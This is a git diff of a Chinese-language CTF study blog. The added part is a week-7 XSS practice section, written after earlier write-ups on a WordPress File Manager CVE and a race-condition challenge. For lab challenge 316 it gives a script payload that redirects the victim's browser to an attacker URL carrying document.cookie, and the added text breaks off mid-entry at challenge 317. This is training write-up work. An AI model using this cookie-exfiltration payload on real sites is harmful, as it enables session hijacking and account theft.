@@ -1,4 +1,4 @@
----
+﻿---
 title: "2026年11月第1周周报"
 date: 2026-11-07
 published: 2026-11-07
@@ -4670,6 +4670,7 @@ http://80-a98c8417-2ebb-4b7f-a62f-afcdfdb753e9.challenge.ctfplus.cn/wp-content/p
 
 **一句话总结**：<font color="red">这题根本没让你打进去，是让你"认出来"——首页三个 WordPress 特征认出框架，`readme.txt` 的 `Stable tag: 6.0` 认出插件版本，再把 6.0 对到 CVE-2020-25213，flag 就是 `flag{CVE-2020-25213_wp-file-manager}`；顺手 POST 一次 connector 只是为了证明这个 CVE 在这个容器上确实成立。</font>
 
+---
 ## 八.极客大挑战 2023 web-n00b_Upload（Web-文件上传 RCE）
 
 ### 1.题目与思路
@@ -5281,3 +5282,38 @@ for($i=0;$i -lt 300;$i++){
 - **`arraybuffer`**：前端把响应当二进制收，说明 `login.php` 原本要回一份文件流（这里用不上）。
 
 **一句话总结**：<font color="red">登录框是幌子，真入口是 `check.php`；token 就是 `md5(当前分钟)`，`key.dat` 直接可下，于是"MD5 相同"这关白送；真正要绕的是"SHA512 必须不同"—— 只能在 `md5_file()` 和 `hash_file()` 之间把 `flag.dat` 换掉，300 个并发 curl 交错打，第 48 个请求抢进了那道缝。</font>
+# week 7
+## XSS专练
+#### <font color="red">在开始练题之前我先简述一下我理解的xss
+##### ：首先它分为3个部分反射型xss，存储型xss，DOM型xss
+##### 1.反射型xss，将我所输入的payload包含外带网址要读取的新消息，将其输##### 入到留言框等地方，我将生成的链接发给受害人，当他点击这个链接并登录账号就会，在我的网址上（外带网址里显现出cookie等数据），如果该网站的校验不严格（没开httponly，没将“<“等特殊符号转义 ）或者说账号登陆看cookie里的session
+##### 2.存储型xss，我写的payload被永久拼进了服务器代码中，以后任何用户登陆进去都会触发我留下的攻击
+##### 3.xss能成功的主要原因，浏览器会自动阅读HTML，当看到如
+```
+<scipt>,<body>,<svg>等事件标签就会自动执行其中的js代码
+```
+4.一般情况下我们要看看自己输入的内容被拼进了哪里，比如HTML文本区<div》，url地址栏（这时就要用到JavaScript伪协议）还有js代码属性串里，我们需要针对性的构造payload，比如用这几个闭合前面 “ " ” “ ' ”  “ > ”
+
+</font>
+
+### 316
+##### 1.这个题先看看有没有注入点，看看浏览器能执行什么事件标签，先试< scrpt>
+```
+payload:<script>alert(1)</script>
+```
+![alt text](image-104.png)
+![alt text](image-103.png)
+得出能包含cookie外带网址(不是靶机网址)
+```
+构造payload：<script>location.href='网址/?c='+document.cookie</script>
+```
+#### <font color="red">2.这里因为我没有自己的网址，所以用的是其他平台上面有的网址，不过他们固定的脚本，及访问后会执行他们写好的脚本，我不需要构建脚本但我会将本后的脚本及执行原理阐释清楚；平台脚本版是 "读 cookie + 上报" 都封装在远程 JS 里。手写版就是把这几步**摊开自己写**，你能看清每一步。
+</font>
+
+![alt text](image-105.png)
+
+补充了
+![alt text](image-106.png)
+### 317
+#### 1.算了虽然平台的工具很不错，但还是要亲身体会好一点，我将我的blog改造了一下
+##### 2.
